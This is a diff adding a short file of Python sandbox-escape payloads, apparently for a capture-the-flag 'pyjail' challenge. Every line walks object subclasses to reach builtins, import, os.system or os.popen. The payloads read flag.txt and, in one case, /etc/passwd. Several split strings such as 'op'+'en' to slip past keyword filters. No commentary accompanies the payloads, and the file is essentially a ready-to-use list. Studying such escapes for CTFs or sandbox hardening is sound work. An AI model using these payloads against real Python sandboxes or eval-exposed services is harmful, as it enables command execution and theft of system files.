@@ -1,0 +1,15 @@
+().__class__.__class__.__subclasses__(().__class__.__class__)[0].register.__builtins__['__import__']('subprocess').run(['cat','flag.txt'])
+
+().__class__.__class__.__subclasses__(().__class__.__class__)[0].register.__builtins__['__import__']('os').system('cat /etc/passwd')
+
+[i for i in ().__class__.__mro__[1].__subclasses__() if "catch" in i.__name__][0].__init__.__getattribute__("__glo"+"bals__")["__buil"+"tins__"]["op"+"en"]("fl"+"ag.txt").__getattribute__("re"+"ad")()
+
+[i for i in ().__class__.__mro__[1].__subclasses__() if i.__name__ == "catch_warnings"][0].__init__.__getattribute__("__glo"+"bals__").__getitem__("__buil"+"tins__").__getitem__("op"+"en")("fl"+"ag.txt").__getattribute__("re"+"ad")()
+
+[i for i in ().__class__.__mro__[1].__subclasses__() if i.__name__=="BuiltinIm" + "porter"][0].load_module("bui" + "ltins").__getattribute__("op"+"en")("fl"+"ag.txt").__getattribute__("re"+"ad")()
+
+[
+    line for line in 
+    [c for c in ().__class__.__base__.__subclasses__() if c.__name__ == 'Any'][0].__class__.__dict__['__instancecheck__'].__getattribute__('__glo' + 'bals__')['s' + 'ys'].modules['o' + 's'].__getattribute__('pop' + 'en')('cat /f?ag.txt 2>&1')
+]
+
